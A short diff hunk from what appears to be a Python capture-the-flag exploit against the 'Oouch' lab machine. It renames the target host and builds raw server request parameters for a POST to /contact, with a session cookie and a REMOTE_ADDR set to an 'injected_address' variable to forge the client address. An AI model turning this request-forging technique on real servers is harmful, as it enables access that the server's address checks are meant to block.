@@ -46,11 +46,11 @@ def main():
         "REQUEST_METHOD": "POST",
         "REQUEST_URI": "/contact",
         "DOCUMENT_BODY": body,
-        "HTTP_HOST": "consumer.oouch.htb:5000",
+        "HTTP_HOST": "consumer.oouch.trytopwn.test:5000",
         "CONTENT_LENGTH": str(len(body.encode("utf-8"))),
         "CONTENT_TYPE": "application/x-www-form-urlencoded",
         "HTTP_COOKIE": "session=" + cookie,
-        "SERVER_NAME": "consumer.oouch.htb",
+        "SERVER_NAME": "consumer.oouch.trytopwn.test",
         "SERVER_PORT": "5000",
         "REMOTE_ADDR": injected_address,
     }
